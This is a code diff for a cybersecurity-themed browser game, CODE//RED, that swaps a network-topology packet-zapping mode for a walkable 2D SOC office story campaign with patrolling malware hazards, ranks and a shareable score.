-  state.usedAbilities.scan = true;
-  e.currentTarget.disabled = true;
-  AudioEngine.play('ability');
-  const step = state.activeMission.steps[state.stepIndex];
-  state.activeTab = step.hintTab;
-  state.hintRevealed = true;
-  renderLogs();
-  setFeedback(`DEEP SCAN COMPLETE: Switched to ${step.hintTab.toUpperCase()} tab and highlighted the smoking gun telemetry entry.`, 'good');
-});
-
-document.getElementById('abauto').addEventListener('click', e => {
-  if (state.usedAbilities.auto) return;
-  state.usedAbilities.auto = true;
-  e.currentTarget.disabled = true;
-  AudioEngine.play('ability');
-  state.integrity = Math.min(100, state.integrity + 15);
-  updateHUD();
-  setFeedback('AUTO SHIELD DEPLOYED: Restored +15% Network Integrity across core VLAN segments.', 'good');
-});
-
-function endMission(won) {
+function endStory(won) {
   clearInterval(state.timerInterval);
   if ('speechSynthesis' in window) window.speechSynthesis.cancel();
-  const m = state.activeMission;
+  const s = state.activeStory;
   const modal = document.getElementById('debriefmodal');
   const rankEl = document.getElementById('debriefrank');
   const titleEl = document.getElementById('debrieftitle');
@@ -2424,31 +1918,31 @@ function endMission(won) {
 
   let rank = 'BREACH FAILED';
   if (won) {
-    if (state.integrity >= 85 && state.timeLeft >= 45) rank = 'S RANK';
+    if (state.integrity >= 85 && state.timeLeft >= 60) rank = 'S RANK';
     else if (state.integrity >= 60) rank = 'A RANK';
     else rank = 'B RANK';
 
-    state.progress[m.id] = { rank, time: timeStr };
-    localStorage.setItem('coderedprogress', JSON.stringify(state.progress));
+    state.progress[s.id] = { rank, time: timeStr };
+    localStorage.setItem('coderedstoryprogress', JSON.stringify(state.progress));
 
-    rankEl.textContent = `${rank} // INCIDENT COMMANDER`;
+    rankEl.textContent = `${rank} // ${s.charName.toUpperCase()}`;
     rankEl.classList.remove('fail');
-    titleEl.textContent = `${m.title} Contained`;
-    metaEl.textContent = `INTEGRITY: ${state.integrity}% // PACKETS ZAPPED: ${state.zappedCount} // ${m.certLabels.join(' · ')}`;
+    titleEl.textContent = `${s.title} Complete`;
+    metaEl.textContent = `INTEGRITY: ${state.integrity}% // TIME LEFT: ${timeStr} // ${s.charRole}`;
     AudioEngine.play('good');
   } else {
     rankEl.textContent = 'SYSTEM COMPROMISED // BREACH LOST';
     rankEl.classList.add('fail');
-    titleEl.textContent = `${m.title} Escalated`;
-    metaEl.textContent = `INTEGRITY: ${state.integrity}% // PACKETS ZAPPED: ${state.zappedCount}`;
+    titleEl.textContent = `${s.title} Failed`;
+    metaEl.textContent = `INTEGRITY: ${state.integrity}% // TIME LEFT: ${timeStr}`;
     AudioEngine.play('bad');
   }
 
-  bodyEl.innerHTML = `<strong>INCIDENT COMMANDER &amp; TECHNICAL DEBRIEF:</strong><br><br>${m.debrief}`;
+  bodyEl.innerHTML = `<strong>AFTER ACTION &amp; CERTIFICATION DEBRIEF:</strong><br><br>${s.debrief}`;
   modal.classList.remove('hidden');
 
   document.getElementById('copyscorebtn').onclick = () => {
-    const shareText = `CODE//RED Incident Command Report\nOperation: ${m.title} (${m.certLabels.join(' / ')})\nResult: ${rank} | Integrity: ${state.integrity}% | Packets Zapped: ${state.zappedCount}\nPlay free at camerynpurvey.com`;
+    const shareText = `CODE//RED 2D Story Campaign\nOperative: ${s.charName} (${s.title})\nResult: ${rank} | Integrity: ${state.integrity}% | Time Left: ${timeStr}\nPlay free at camerynpurvey.com`;
     navigator.clipboard.writeText(shareText);
     document.getElementById('copyscorebtn').textContent = 'COPIED TO CLIPBOARD!';
     setTimeout(() => {
@@ -2460,13 +1954,14 @@ function endMission(won) {
 function exitToLobby() {
   clearInterval(state.timerInterval);
   if ('speechSynthesis' in window) window.speechSynthesis.cancel();
-  state.activeMission = null;
+  state.activeStory = null;
+  state.dialogOpen = false;
   document.getElementById('debriefmodal').classList.add('hidden');
   document.getElementById('gameview').classList.add('hidden');
   document.getElementById('abortbtn').classList.add('hidden');
   document.getElementById('lobbyview').classList.remove('hidden');
   document.getElementById('navtabsbar').classList.remove('hidden');
-  document.getElementById('defcontext').textContent = 'CONDITION 2 // HIGH ALERT';
+  document.getElementById('defcontext').textContent = 'CONDITION 2 // SOC HQ';
   resizeCanvases();
   renderLobby();
 }
@@ -2474,6 +1969,234 @@ function exitToLobby() {
 document.getElementById('backlobbybtn').addEventListener('click', exitToLobby);
 document.getElementById('abortbtn').addEventListener('click', exitToLobby);
 
+/* 2D Walkable SOC Office & Server Vault Loop */
+let animTick = 0;
+
+function updateAndDrawOffice() {
+  if (!state.activeStory) {
+    requestAnimationFrame(updateAndDrawOffice);
+    return;
+  }
+
+  if (officeCanvas.width !== 960) {
+    officeCanvas.width = 960;
+    officeCanvas.height = 490;
+  }
+
+  animTick += 0.05;
+  const p = state.player;
+
+  /* Update Player Movement when Dialogue is Closed */
+  if (!state.dialogOpen) {
+    let dx = 0;
+    let dy = 0;
+    if (state.keys['w'] || state.keys['arrowup']) dy -= 1;
+    if (state.keys['s'] || state.keys['arrowdown']) dy += 1;
+    if (state.keys['a'] || state.keys['arrowleft']) dx -= 1;
+    if (state.keys['d'] || state.keys['arrowright']) dx += 1;
+
+    if (dx !== 0 || dy !== 0) {
+      const len = Math.hypot(dx, dy);
+      p.x += (dx / len) * p.speed;
+      p.y += (dy / len) * p.speed;
+      p.tx = p.x;
+      p.ty = p.y;
+    } else {
+      const distToTarget = Math.hypot(p.tx - p.x, p.ty - p.y);
+      if (distToTarget > 4) {
+        p.x += ((p.tx - p.x) / distToTarget) * p.speed;
+        p.y += ((p.ty - p.y) / distToTarget) * p.speed;
+      }
+    }
+
+    /* Keep Player Inside Office Bounds & Glass Partition Wall */
+    p.x = Math.max(38, Math.min(922, p.x));
+    p.y = Math.max(55, Math.min(445, p.y));
+
+    /* Glass Partition Wall at x = 440 with doorway gap y = 205 to 295 */
+    if (p.x > 426 && p.x < 454 && (p.y < 205 || p.y > 295)) {
+      if (p.x <= 440) p.x = 426;
+      else p.x = 454;
+    }
+
+    if (p.invuln > 0) p.invuln--;
+
+    /* Update Patrolling Red Malware Sparks in Server Vault */
+    state.sparks.forEach(sp => {
+      sp.y += sp.vy;
+      if (sp.y <= sp.minY || sp.y >= sp.maxY) sp.vy *= -1;
+
+      const hitDist = Math.hypot(p.x - sp.x, p.y - sp.y);
+      if (hitDist < 24 && p.invuln === 0) {
+        p.invuln = 60;
+        AudioEngine.play('bad');
+        triggerDamageEffect();
+        state.integrity = Math.max(0, state.integrity - 10);
+        updateQuestHUD();
+        if (state.integrity <= 0) {
+          endStory(false);
+        }
+      }
+    });
+  }
+
+  /* Check Nearby Station */
+  let closest = null;
+  let minD = 68;
+  STATIONS.forEach(st => {
+    const d = Math.hypot(p.x - st.x, p.y - st.y);
+    if (d < minD) {
+      minD = d;
+      closest = st;
+    }
+  });
+  state.nearStation = closest;
+  document.getElementById('nearbylbl').textContent = closest ? `${closest.label} [PRESS E]` : 'NONE';
+
+  /* DRAW 2D WORLD */
+  oCtx.clearRect(0, 0, 960, 490);
+
+  /* Floor Tiles */
+  oCtx.fillStyle = '#09070b';
+  oCtx.fillRect(0, 0, 960, 490);
+  oCtx.strokeStyle = 'rgba(255, 255, 255, 0.035)';
+  oCtx.lineWidth = 1;
+  for (let gx = 0; gx < 960; gx += 40) {
+    oCtx.beginPath(); oCtx.moveTo(gx, 0); oCtx.lineTo(gx, 490); oCtx.stroke();
+  }
+  for (let gy = 0; gy < 490; gy += 40) {
+    oCtx.beginPath(); oCtx.moveTo(0, gy); oCtx.lineTo(960, gy); oCtx.stroke();
+  }
+
+  /* Room Labels */
+  oCtx.fillStyle = 'rgba(0, 229, 255, 0.14)';
+  oCtx.font = 'bold 26px Courier New, monospace';
+  oCtx.fillText('SOC COMMAND FLOOR', 85, 260);
+
+  oCtx.fillStyle = 'rgba(255, 42, 75, 0.14)';
+  oCtx.fillText('HIGH SECURITY SERVER VAULT', 505, 260);
+
+  /* Outer Walls */
+  oCtx.strokeStyle = '#752038';
+  oCtx.lineWidth = 6;
+  oCtx.strokeRect(16, 32, 928, 436);
+
+  /* Glass Partition Wall Separating SOC Floor & Server Vault */
+  oCtx.strokeStyle = '#00e5ff';
+  oCtx.lineWidth = 4;
+  oCtx.beginPath();
+  oCtx.moveTo(440, 32);
+  oCtx.lineTo(440, 200);
+  oCtx.moveTo(440, 300);
+  oCtx.lineTo(440, 468);
+  oCtx.stroke();
+
+  oCtx.fillStyle = '#00e5ff';
+  oCtx.font = 'bold 11px Courier New, monospace';
+  oCtx.fillText('VAULT DOOR', 404, 254);
+
+  /* Draw Stations & Server Racks */
+  const currentTargetId = state.activeStory.chapters[state.chapterIndex].targetStation;
+
+  STATIONS.forEach(st => {
+    const isObjective = st.id === currentTargetId;
+
+    /* Pulsing Yellow Quest Ring */
+    if (isObjective) {
+      const r = 34 + Math.sin(animTick * 2) * 6;
+      oCtx.strokeStyle = '#ffaa00';
+      oCtx.lineWidth = 2.5;
+      oCtx.beginPath();
+      oCtx.arc(st.x, st.y, r, 0, Math.PI * 2);
+      oCtx.stroke();
+
+      oCtx.fillStyle = '#ffaa00';
+      oCtx.font = 'bold 12px Courier New, monospace';
+      oCtx.textAlign = 'center';
+      oCtx.fillText('▼ TARGET ▼', st.x, st.y - 34);
+    }
+
+    if (st.id === 'ciso') {
+      /* Command Desk + CISO NPC */
+      oCtx.fillStyle = '#1f1520';
+      oCtx.strokeStyle = '#ffaa00';
+      oCtx.lineWidth = 2;
+      oCtx.fillRect(st.x - 36, st.y - 18, 72, 36);
+      oCtx.strokeRect(st.x - 36, st.y - 18, 72, 36);
+
+      oCtx.fillStyle = '#ffaa00';
+      oCtx.beginPath();
+      oCtx.arc(st.x, st.y - 4, 11, 0, Math.PI * 2);
+      oCtx.fill();
+    } else if (st.id === 'siemwall') {
+      /* Glowing SIEM Wall Monitors */
+      oCtx.fillStyle = '#0a1f29';
+      oCtx.strokeStyle = '#00e5ff';
+      oCtx.lineWidth = 2.5;
+      oCtx.fillRect(st.x - 24, st.y - 45, 48, 90);
+      oCtx.strokeRect(st.x - 24, st.y - 45, 48, 90);
+    } else {
+      /* Server Rack Unit */
+      oCtx.fillStyle = isObjective ? '#2e0b16' : '#141018';
+      oCtx.strokeStyle = isObjective ? '#ff2a4b' : st.color;
+      oCtx.lineWidth = 2.2;
+      oCtx.fillRect(st.x - 24, st.y - 24, 48, 48);
+      oCtx.strokeRect(st.x - 24, st.y - 24, 48, 48);
+
+      /* Blinking Server LEDs */
+      oCtx.fillStyle = Math.sin(animTick * 3 + st.x) > 0 ? '#00ff88' : '#ff2a4b';
+      oCtx.fillRect(st.x - 14, st.y - 12, 8, 5);
+      oCtx.fillRect(st.x - 14, st.y + 4, 8, 5);
+    }
+
+    oCtx.fillStyle = '#ffffff';
+    oCtx.font = 'bold 12px Courier New, monospace';
+    oCtx.textAlign = 'center';
+    oCtx.fillText(st.label, st.x, st.y + 38);
+  });
+
+  /* Draw Patrolling Red Malware Sparks */
+  state.sparks.forEach(sp => {
+    oCtx.fillStyle = 'rgba(255, 42, 75, 0.25)';
+    oCtx.beginPath();
+    oCtx.arc(sp.x, sp.y, 18 + Math.sin(animTick * 4) * 3, 0, Math.PI * 2);
+    oCtx.fill();
+
+    oCtx.fillStyle = '#ff2a4b';
+    oCtx.beginPath();
+    oCtx.arc(sp.x, sp.y, 9, 0, Math.PI * 2);
+    oCtx.fill();
+
+    oCtx.fillStyle = '#ffffff';
+    oCtx.font = 'bold 10px Courier New, monospace';
+    oCtx.textAlign = 'center';
+    oCtx.fillText('!', sp.x, sp.y + 3);
+  });
+
+  /* Draw Walkable Player Character */
+  if (p.invuln === 0 || Math.floor(p.invuln / 4) % 2 === 0) {
+    oCtx.fillStyle = state.activeStory.charColor;
+    oCtx.strokeStyle = '#ffffff';
+    oCtx.lineWidth = 2.2;
+    oCtx.beginPath();
+    oCtx.arc(p.x, p.y, 15, 0, Math.PI * 2);
+    oCtx.fill();
+    oCtx.stroke();
+
+    /* Character Visor */
+    oCtx.fillStyle = '#050305';
+    oCtx.fillRect(p.x - 8, p.y - 5, 16, 5);
+
+    oCtx.fillStyle = '#ffffff';
+    oCtx.font = 'bold 12px Courier New, monospace';
+    oCtx.textAlign = 'center';
+    oCtx.fillText(state.activeStory.charName.toUpperCase(), p.x, p.y - 22);
+  }
+
+  requestAnimationFrame(updateAndDrawOffice);
+}
+
+/* Dotted Matrix World Map on Lobby */
 const worldCanvas = document.getElementById('worldcanvas');
 const wCtx = worldCanvas.getContext('2d');
 let arcs = [];
@@ -2485,15 +2208,6 @@ function resizeCanvases() {
     if (wRect.width > 0) {
       worldCanvas.width = wRect.width;
       worldCanvas.height = wRect.height;
-    }
-  }
-
-  const tCanvas = document.getElementById('topocanvas');
-  if (tCanvas && tCanvas.parentElement) {
-    const tRect = tCanvas.parentElement.getBoundingClientRect();
-    if (tRect.width > 0) {
-      tCanvas.width = tRect.width;
-      tCanvas.height = tRect.height;
     }
   }
 }
@@ -2625,256 +2339,10 @@ function drawWorldMap() {
   requestAnimationFrame(drawWorldMap);
 }
 
-const topoCanvas = document.getElementById('topocanvas');
-const tCtx = topoCanvas.getContext('2d');
-let pulsePhase = 0;
-
-topoCanvas.addEventListener('click', e => {
-  if (!state.activeMission) return;
-  const rect = topoCanvas.getBoundingClientRect();
-  const mx = e.clientX - rect.left;
-  const my = e.clientY - rect.top;
-
-  let zapped = false;
-  for (let i = state.enemyPackets.length - 1; i >= 0; i--) {
-    const pkt = state.enemyPackets[i];
-    const dist = Math.hypot(mx - pkt.x, my - pkt.y);
-    if (dist <= 22) {
-      AudioEngine.play('zap');
-      state.enemyPackets.splice(i, 1);
-      state.zappedCount++;
-      state.integrity = Math.min(100, state.integrity + 2);
-      document.getElementById('zappedlbl').textContent = state.zappedCount;
-      updateHUD();
-      state.explosions.push({ x: pkt.x, y: pkt.y, r: 4, alpha: 1 });
-      zapped = true;
-      break;
-    }
-  }
-  if (zapped) return;
-
-  NODES.forEach(node => {
-    const nx = node.rx * topoCanvas.width;
-    const ny = node.ry * topoCanvas.height;
-    const dist = Math.hypot(mx - nx, my - ny);
-    if (dist <= 38) {
-      AudioEngine.play('click');
-      state.selectedNode = node.id;
-      updateSelectedNodeLabel();
-    }
-  });
-});
-
-function spawnEnemyPacket(w, h, targetId) {
-  const targetNode = NODES.find(n => n.id === targetId) || NODES[1];
-  const validLinks = LINKS.filter(([a, b]) => a === targetNode.id || b === targetNode.id);
-  const chosen = validLinks[Math.floor(Math.random() * validLinks.length)];
-  const sourceId = chosen[0] === targetNode.id ? chosen[1] : chosen[0];
-  const sourceNode = NODES.find(n => n.id === sourceId);
-
-  state.enemyPackets.push({
-    sx: sourceNode.rx * w,
-    sy: sourceNode.ry * h,
-    tx: targetNode.rx * w,
-    ty: targetNode.ry * h,
-    x: sourceNode.rx * w,
-    y: sourceNode.ry * h,
-    t: 0,
-    speed: 0.0045 + Math.random() * 0.003
-  });
-}
-
-function drawNodeGlyph(ctx, id, nx, ny, color) {
-  ctx.strokeStyle = color;
-  ctx.fillStyle = color;
-  ctx.lineWidth = 1.8;
-
-  if (id === 'EDGEFW') {
-    ctx.beginPath();
-    ctx.moveTo(nx, ny - 10);
-    ctx.lineTo(nx + 9, ny - 6);
-    ctx.lineTo(nx + 7, ny + 5);
-    ctx.lineTo(nx, ny + 11);
-    ctx.lineTo(nx - 7, ny + 5);
-    ctx.lineTo(nx - 9, ny - 6);
-    ctx.closePath();
-    ctx.stroke();
-  } else if (id === 'WEB01') {
-    ctx.strokeRect(nx - 9, ny - 9, 18, 7);
-    ctx.strokeRect(nx - 9, ny + 1, 18, 7);
-    ctx.fillRect(nx - 6, ny - 6, 2, 2);
-    ctx.fillRect(nx - 6, ny + 4, 2, 2);
-  } else if (id === 'MAILGW') {
-    ctx.strokeRect(nx - 9, ny - 7, 18, 14);
-    ctx.beginPath();
-    ctx.moveTo(nx - 9, ny - 7);
-    ctx.lineTo(nx, ny + 1);
-    ctx.lineTo(nx + 9, ny - 7);
-    ctx.stroke();
-  } else if (id === 'ADDC01') {
-    ctx.strokeRect(nx - 7, ny - 2, 14, 10);
-    ctx.beginPath();
-    ctx.arc(nx, ny - 2, 5, Math.PI, 0);
-    ctx.stroke();
-  } else if (id === 'DBPROD') {
-    ctx.beginPath();
-    ctx.ellipse(nx, ny - 6, 9, 4, 0, 0, Math.PI * 2);
-    ctx.stroke();
-    ctx.beginPath();
-    ctx.moveTo(nx - 9, ny - 6);
-    ctx.lineTo(nx - 9, ny + 6);
-    ctx.ellipse(nx, ny + 6, 9, 4, 0, 0, Math.PI);
-    ctx.lineTo(nx + 9, ny - 6);
-    ctx.stroke();
-  } else if (id === 'AWSIAM') {
-    ctx.beginPath();
-    ctx.arc(nx - 4, ny + 2, 5, Math.PI * 0.5, Math.PI * 1.5);
-    ctx.arc(nx + 1, ny - 2, 6, Math.PI, 0);
-    ctx.arc(nx + 6, ny + 2, 4, Math.PI * 1.5, Math.PI * 0.5);
-    ctx.closePath();
-    ctx.stroke();
-  }
-}
-
-function drawTopoMap() {
-  if (!state.activeMission) {
-    requestAnimationFrame(drawTopoMap);
-    return;
-  }
-
-  const w = topoCanvas.width;
-  const h = topoCanvas.height;
-  if (w === 0 || h === 0) resizeCanvases();
-
-  tCtx.clearRect(0, 0, w, h);
-  pulsePhase += state.frozen ? 0.005 : 0.032;
-
-  const step = state.activeMission.steps[state.stepIndex];
-  const targetId = step ? step.targetNode : null;
-
-  if (!state.frozen && Math.random() < 0.025 && state.enemyPackets.length < 4 && targetId) {
-    spawnEnemyPacket(w, h, targetId);
-  }
-
-  LINKS.forEach(([idA, idB]) => {
-    const nA = NODES.find(n => n.id === idA);
-    const nB = NODES.find(n => n.id === idB);
-    const x1 = nA.rx * w, y1 = nA.ry * h;
-    const x2 = nB.rx * w, y2 = nB.ry * h;
-
-    const isHot = (idA === targetId || idB === targetId);
-    tCtx.strokeStyle = isHot ? 'rgba(255, 42, 75, 0.55)' : 'rgba(176, 150, 159, 0.25)';
-    tCtx.lineWidth = isHot ? 2.4 : 1.6;
-    tCtx.beginPath();
-    tCtx.moveTo(x1, y1);
-    tCtx.lineTo(x2, y2);
-    tCtx.stroke();
-
-    const t = (pulsePhase + (idA.length * 0.2)) % 1;
-    const px = x1 + (x2 - x1) * t;
-    const py = y1 + (y2 - y1) * t;
-    tCtx.fillStyle = '#00e5ff';
-    tCtx.beginPath();
-    tCtx.arc(px, py, 2.5, 0, Math.PI * 2);
-    tCtx.fill();
-  });
-
-  NODES.forEach(node => {
-    const nx = node.rx * w;
-    const ny = node.ry * h;
-    const isTarget = node.id === targetId;
-    const isSelected = node.id === state.selectedNode;
-
-    if (isTarget) {
-      const haloR = 32 + Math.sin(pulsePhase * 3) * 6;
-      tCtx.strokeStyle = 'rgba(255, 42, 75, 0.72)';
-      tCtx.lineWidth = 2.2;
-      tCtx.beginPath();
-      tCtx.arc(nx, ny, haloR, 0, Math.PI * 2);
-      tCtx.stroke();
-    }
-
-    if (isSelected) {
-      tCtx.strokeStyle = '#00e5ff';
-      tCtx.lineWidth = 2.8;
-      tCtx.beginPath();
-      tCtx.arc(nx, ny, 29, 0, Math.PI * 2);
-      tCtx.stroke();
-    }
-
-    tCtx.fillStyle = isTarget ? '#2e0914' : '#140e14';
-    tCtx.strokeStyle = isTarget ? '#ff2a4b' : (isSelected ? '#00e5ff' : '#752038');
-    tCtx.lineWidth = 2.2;
-    tCtx.beginPath();
-    tCtx.arc(nx, ny, 23, 0, Math.PI * 2);
-    tCtx.fill();
-    tCtx.stroke();
-
-    drawNodeGlyph(tCtx, node.id, nx, ny, isTarget ? '#ff8095' : '#00e5ff');
-
-    tCtx.fillStyle = '#ffffff';
-    tCtx.font = 'bold 13px Courier New, monospace';
-    tCtx.textAlign = 'center';
-    tCtx.fillText(node.label, nx, ny + 40);
-
-    tCtx.fillStyle = isTarget ? '#ff94a6' : '#b0969f';
-    tCtx.font = '11px Courier New, monospace';
-    tCtx.fillText(node.role, nx, ny + 54);
-  });
-
-  for (let i = state.enemyPackets.length - 1; i >= 0; i--) {
-    const pkt = state.enemyPackets[i];
-    if (!state.frozen) {
-      pkt.t += pkt.speed;
-    }
-    pkt.x = pkt.sx + (pkt.tx - pkt.sx) * pkt.t;
-    pkt.y = pkt.sy + (pkt.ty - pkt.sy) * pkt.t;
-
-    tCtx.strokeStyle = 'rgba(255, 170, 0, 0.85)';
-    tCtx.lineWidth = 1.6;
-    tCtx.beginPath();
-    tCtx.arc(pkt.x, pkt.y, 11, 0, Math.PI * 2);
-    tCtx.stroke();
-
-    tCtx.fillStyle = '#ff2a4b';
-    tCtx.beginPath();
-    tCtx.arc(pkt.x, pkt.y, 6.5, 0, Math.PI * 2);
-    tCtx.fill();
-
-    if (pkt.t >= 1) {
-      state.enemyPackets.splice(i, 1);
-      state.integrity = Math.max(0, state.integrity - 4);
-      AudioEngine.play('bad');
-      updateHUD();
-      if (state.integrity <= 0) {
-        endMission(false);
-        return;
-      }
-    }
-  }
-
-  for (let i = state.explosions.length - 1; i >= 0; i--) {
-    const ex = state.explosions[i];
-    ex.r += 2.2;
-    ex.alpha -= 0.06;
-    if (ex.alpha <= 0) {
-      state.explosions.splice(i, 1);
-      continue;
-    }
-    tCtx.strokeStyle = `rgba(0, 255, 136, ${ex.alpha})`;
-    tCtx.lineWidth = 2.5;
-    tCtx.beginPath();
-    tCtx.arc(ex.x, ex.y, ex.r, 0, Math.PI * 2);
-    tCtx.stroke();
-  }
-
-  requestAnimationFrame(drawTopoMap);
-}
-
 resizeCanvases();
 renderLobby();
 drawWorldMap();
-drawTopoMap();
+updateAndDrawOffice();
 </script>
 </body>
 </html>
